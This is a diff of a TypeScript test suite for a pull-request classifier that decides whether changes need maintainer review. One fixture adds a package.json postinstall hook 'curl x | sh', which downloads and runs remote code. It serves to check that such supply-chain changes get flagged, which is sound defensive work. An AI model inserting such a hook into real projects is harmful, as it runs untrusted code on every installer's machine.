@@ -20,7 +20,7 @@ describe('classify', () => {
   it('判断の要るファイルに触れない小さな refactor は auto-ok', () => {
     const result = classify(
       pr('refactor(main): 重複を消す', [
-        file('src/main/services/core.ts', ['a'], ['b']),
+        file('src/renderer/main/packages/rows.ts', ['a'], ['b']),
       ]),
       policy,
     );
@@ -153,6 +153,56 @@ describe('classify', () => {
         policy,
       ).reasons.join(),
       /固定/,
+    );
+  });
+
+  it('JSX のテキストや複数行の文字列でも日本語の文言の変化を拾う', () => {
+    const jsx = file(
+      'src/renderer/a.tsx',
+      ['      削除(元に戻せません)'],
+      ['      アンインストール'],
+    );
+    assert.match(
+      classify(pr('refactor: x', [jsx]), policy).reasons.join(),
+      /文言/,
+    );
+  });
+
+  it('skipIf などテストを止める修飾を足したら判断が要る', () => {
+    const t = file(
+      'src/a.test.ts',
+      ["  it.skipIf(true)('x', () => {"],
+      ["  it('x', () => {"],
+    );
+    assert.match(classify(pr('test: x', [t]), policy).reasons.join(), /止める/);
+  });
+
+  it('preload と main プロセスのファイルは判断が要る', () => {
+    for (const path of [
+      'src/renderer/main/preload.ts',
+      'src/renderer/main/index.html',
+      'src/main/services/core.ts',
+    ])
+      assert.equal(
+        classify(pr('refactor: x', [file(path, ['a'])]), policy).verdict,
+        'needs-maintainer',
+      );
+  });
+
+  it('dependabot の PR でもバージョン以外の package.json の変更は判断が要る', () => {
+    const scripts = [
+      file('package.json', ['    "postinstall": "curl x | sh",'], []),
+    ];
+    assert.match(
+      classify(
+        pr(
+          'build(deps): bump the minor-and-patch group with 1 update',
+          scripts,
+          'dependabot[bot]',
+        ),
+        policy,
+      ).reasons.join(),
+      /バージョン以外/,
     );
   });
 
